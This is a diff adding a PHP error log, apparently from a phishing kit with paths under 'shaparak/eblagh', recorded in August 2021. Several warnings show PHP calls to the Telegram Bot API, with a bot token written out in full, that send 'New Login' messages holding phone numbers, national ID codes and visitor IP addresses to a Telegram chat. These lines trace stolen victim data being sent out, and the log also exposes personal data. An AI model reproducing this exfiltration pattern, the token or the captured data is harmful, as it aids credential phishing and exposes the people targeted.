@@ -1,0 +1,51 @@
+[05-Aug-2021 09:48:53 UTC] PHP Notice:  Undefined index: e in /home/truszqsv/shaparak/eblagh/2.php on line 23
+[05-Aug-2021 09:48:53 UTC] PHP Warning:  include(../data/.php): failed to open stream: No such file or directory in /home/truszqsv/shaparak/eblagh/2.php on line 24
+[05-Aug-2021 09:48:53 UTC] PHP Warning:  include(../data/.php): failed to open stream: No such file or directory in /home/truszqsv/shaparak/eblagh/2.php on line 24
+[05-Aug-2021 09:48:53 UTC] PHP Warning:  include(): Failed opening '../data/.php' for inclusion (include_path='.:/opt/alt/php72/usr/share/pear') in /home/truszqsv/shaparak/eblagh/2.php on line 24
+[05-Aug-2021 09:48:54 UTC] PHP Warning:  file_get_contents(https://api.telegram.org/bot1601024959:AAHlFOveMibb4B5JhD-aMAVBAuYseivk14o/sendMessage?parse_mode=HTML&amp;chat_id=-546959122&amp;text=%0D%0A%E2%9A%A0%EF%B8%8F+New+Login+%3A+%0D%0A%0D%0A%F0%9F%93%9E+phone+%3A++%3Ccode%3E6663333%3C%2Fcode%3E%0D%0A%F0%9F%94%92+code+meli+%3A++%3Ccode%3E6666666%3C%2Fcode%3E%0D%0A%F0%9F%8C%90IP+%3A%E3%80%8A+45.130.176.249+%E3%80%8B%0D%0A): failed to open stream: HTTP request failed! HTTP/1.1 400 Bad Request
+ in /home/truszqsv/shaparak/eblagh/2.php on line 43
+[05-Aug-2021 09:48:56 UTC] PHP Notice:  Undefined index: e in /home/truszqsv/shaparak/eblagh/2.php on line 23
+[05-Aug-2021 09:48:56 UTC] PHP Warning:  include(../data/.php): failed to open stream: No such file or directory in /home/truszqsv/shaparak/eblagh/2.php on line 24
+[05-Aug-2021 09:48:56 UTC] PHP Warning:  include(../data/.php): failed to open stream: No such file or directory in /home/truszqsv/shaparak/eblagh/2.php on line 24
+[05-Aug-2021 09:48:56 UTC] PHP Warning:  include(): Failed opening '../data/.php' for inclusion (include_path='.:/opt/alt/php72/usr/share/pear') in /home/truszqsv/shaparak/eblagh/2.php on line 24
+[05-Aug-2021 09:48:56 UTC] PHP Notice:  Undefined index: number1 in /home/truszqsv/shaparak/eblagh/2.php on line 33
+[05-Aug-2021 09:48:56 UTC] PHP Notice:  Undefined index: code1 in /home/truszqsv/shaparak/eblagh/2.php on line 34
+[05-Aug-2021 09:48:57 UTC] PHP Warning:  file_get_contents(https://api.telegram.org/bot1601024959:AAHlFOveMibb4B5JhD-aMAVBAuYseivk14o/sendMessage?parse_mode=HTML&amp;chat_id=-546959122&amp;text=%0D%0A%E2%9A%A0%EF%B8%8F+New+Login+%3A+%0D%0A%0D%0A%F0%9F%93%9E+phone+%3A++%3Ccode%3E%3C%2Fcode%3E%0D%0A%F0%9F%94%92+code+meli+%3A++%3Ccode%3E%3C%2Fcode%3E%0D%0A%F0%9F%8C%90IP+%3A%E3%80%8A+62.252.232.7+%E3%80%8B%0D%0A): failed to open stream: HTTP request failed! HTTP/1.1 400 Bad Request
+ in /home/truszqsv/shaparak/eblagh/2.php on line 43
+[05-Aug-2021 09:48:57 UTC] PHP Notice:  Undefined index: e in /home/truszqsv/shaparak/eblagh/2.php on line 23
+[05-Aug-2021 09:48:57 UTC] PHP Warning:  include(../data/.php): failed to open stream: No such file or directory in /home/truszqsv/shaparak/eblagh/2.php on line 24
+[05-Aug-2021 09:48:57 UTC] PHP Warning:  include(../data/.php): failed to open stream: No such file or directory in /home/truszqsv/shaparak/eblagh/2.php on line 24
+[05-Aug-2021 09:48:57 UTC] PHP Warning:  include(): Failed opening '../data/.php' for inclusion (include_path='.:/opt/alt/php72/usr/share/pear') in /home/truszqsv/shaparak/eblagh/2.php on line 24
+[05-Aug-2021 09:48:58 UTC] PHP Warning:  file_get_contents(https://api.telegram.org/bot1601024959:AAHlFOveMibb4B5JhD-aMAVBAuYseivk14o/sendMessage?parse_mode=HTML&amp;chat_id=-546959122&amp;text=%0D%0A%E2%9A%A0%EF%B8%8F+New+Login+%3A+%0D%0A%0D%0A%F0%9F%93%9E+phone+%3A++%3Ccode%3E09995%3C%2Fcode%3E%0D%0A%F0%9F%94%92+code+meli+%3A++%3Ccode%3E05404046%3C%2Fcode%3E%0D%0A%F0%9F%8C%90IP+%3A%E3%80%8A+5.112.84.214+%E3%80%8B%0D%0A): failed to open stream: HTTP request failed! HTTP/1.1 400 Bad Request
+ in /home/truszqsv/shaparak/eblagh/2.php on line 43
+[05-Aug-2021 09:50:03 UTC] PHP Notice:  Undefined index: e in /home/truszqsv/shaparak/eblagh/2.php on line 23
+[05-Aug-2021 09:50:03 UTC] PHP Warning:  include(../data/.php): failed to open stream: No such file or directory in /home/truszqsv/shaparak/eblagh/2.php on line 24
+[05-Aug-2021 09:50:03 UTC] PHP Warning:  include(../data/.php): failed to open stream: No such file or directory in /home/truszqsv/shaparak/eblagh/2.php on line 24
+[05-Aug-2021 09:50:03 UTC] PHP Warning:  include(): Failed opening '../data/.php' for inclusion (include_path='.:/opt/alt/php72/usr/share/pear') in /home/truszqsv/shaparak/eblagh/2.php on line 24
+[05-Aug-2021 09:50:04 UTC] PHP Warning:  file_get_contents(https://api.telegram.org/bot1601024959:AAHlFOveMibb4B5JhD-aMAVBAuYseivk14o/sendMessage?parse_mode=HTML&amp;chat_id=-546959122&amp;text=%0D%0A%E2%9A%A0%EF%B8%8F+New+Login+%3A+%0D%0A%0D%0A%F0%9F%93%9E+phone+%3A++%3Ccode%3E555585555%3C%2Fcode%3E%0D%0A%F0%9F%94%92+code+meli+%3A++%3Ccode%3E885655%3C%2Fcode%3E%0D%0A%F0%9F%8C%90IP+%3A%E3%80%8A+5.112.84.214+%E3%80%8B%0D%0A): failed to open stream: HTTP request failed! HTTP/1.1 400 Bad Request
+ in /home/truszqsv/shaparak/eblagh/2.php on line 43
+[05-Aug-2021 10:40:16 UTC] PHP Warning:  file(re.txt): failed to open stream: No such file or directory in /home/truszqsv/shaparak/eblagh/ex.php on line 15
+[05-Aug-2021 10:40:16 UTC] PHP Warning:  Invalid argument supplied for foreach() in /home/truszqsv/shaparak/eblagh/ex.php on line 16
+[05-Aug-2021 10:40:16 UTC] PHP Notice:  Undefined index: phone in /home/truszqsv/shaparak/eblagh/ex.php on line 40
+[05-Aug-2021 10:40:16 UTC] PHP Notice:  Undefined variable: tel in /home/truszqsv/shaparak/eblagh/ex.php on line 47
+[05-Aug-2021 10:40:16 UTC] PHP Notice:  Undefined variable: cod in /home/truszqsv/shaparak/eblagh/ex.php on line 49
+[05-Aug-2021 10:43:07 UTC] PHP Warning:  file(re.txt): failed to open stream: No such file or directory in /home/truszqsv/shaparak/eblagh/ex.php on line 15
+[05-Aug-2021 10:43:07 UTC] PHP Warning:  Invalid argument supplied for foreach() in /home/truszqsv/shaparak/eblagh/ex.php on line 16
+[05-Aug-2021 10:43:07 UTC] PHP Notice:  Undefined index: phone in /home/truszqsv/shaparak/eblagh/ex.php on line 40
+[05-Aug-2021 10:43:07 UTC] PHP Notice:  Undefined variable: tel in /home/truszqsv/shaparak/eblagh/ex.php on line 47
+[05-Aug-2021 10:43:07 UTC] PHP Notice:  Undefined variable: cod in /home/truszqsv/shaparak/eblagh/ex.php on line 49
+[05-Aug-2021 10:43:08 UTC] PHP Warning:  file(re.txt): failed to open stream: No such file or directory in /home/truszqsv/shaparak/eblagh/ex.php on line 15
+[05-Aug-2021 10:43:08 UTC] PHP Warning:  Invalid argument supplied for foreach() in /home/truszqsv/shaparak/eblagh/ex.php on line 16
+[05-Aug-2021 10:43:08 UTC] PHP Notice:  Undefined index: phone in /home/truszqsv/shaparak/eblagh/ex.php on line 40
+[05-Aug-2021 10:43:08 UTC] PHP Notice:  Undefined variable: tel in /home/truszqsv/shaparak/eblagh/ex.php on line 47
+[05-Aug-2021 10:43:08 UTC] PHP Notice:  Undefined variable: cod in /home/truszqsv/shaparak/eblagh/ex.php on line 49
+[05-Aug-2021 10:47:15 UTC] PHP Warning:  file(re.txt): failed to open stream: No such file or directory in /home/truszqsv/shaparak/eblagh/ex.php on line 15
+[05-Aug-2021 10:47:15 UTC] PHP Warning:  Invalid argument supplied for foreach() in /home/truszqsv/shaparak/eblagh/ex.php on line 16
+[05-Aug-2021 11:01:25 UTC] PHP Warning:  file(re.txt): failed to open stream: No such file or directory in /home/truszqsv/shaparak/eblaghe/ex.php on line 15
+[05-Aug-2021 11:01:25 UTC] PHP Warning:  Invalid argument supplied for foreach() in /home/truszqsv/shaparak/eblaghe/ex.php on line 16
+[23-Aug-2021 19:44:27 UTC] PHP Warning:  file(re.txt): failed to open stream: No such file or directory in /home/truszqsv/shaparak/eblaghe/ex.php on line 15
+[23-Aug-2021 19:44:27 UTC] PHP Warning:  Invalid argument supplied for foreach() in /home/truszqsv/shaparak/eblaghe/ex.php on line 16
+[24-Aug-2021 08:53:10 UTC] PHP Warning:  file(re.txt): failed to open stream: No such file or directory in /home/truszqsv/shaparak/eblaghe/ex.php on line 15
+[24-Aug-2021 08:53:10 UTC] PHP Warning:  Invalid argument supplied for foreach() in /home/truszqsv/shaparak/eblaghe/ex.php on line 16
+[24-Aug-2021 08:53:36 UTC] PHP Warning:  file(re.txt): failed to open stream: No such file or directory in /home/truszqsv/shaparak/eblaghe/ex.php on line 15
+[24-Aug-2021 08:53:36 UTC] PHP Warning:  Invalid argument supplied for foreach() in /home/truszqsv/shaparak/eblaghe/ex.php on line 16
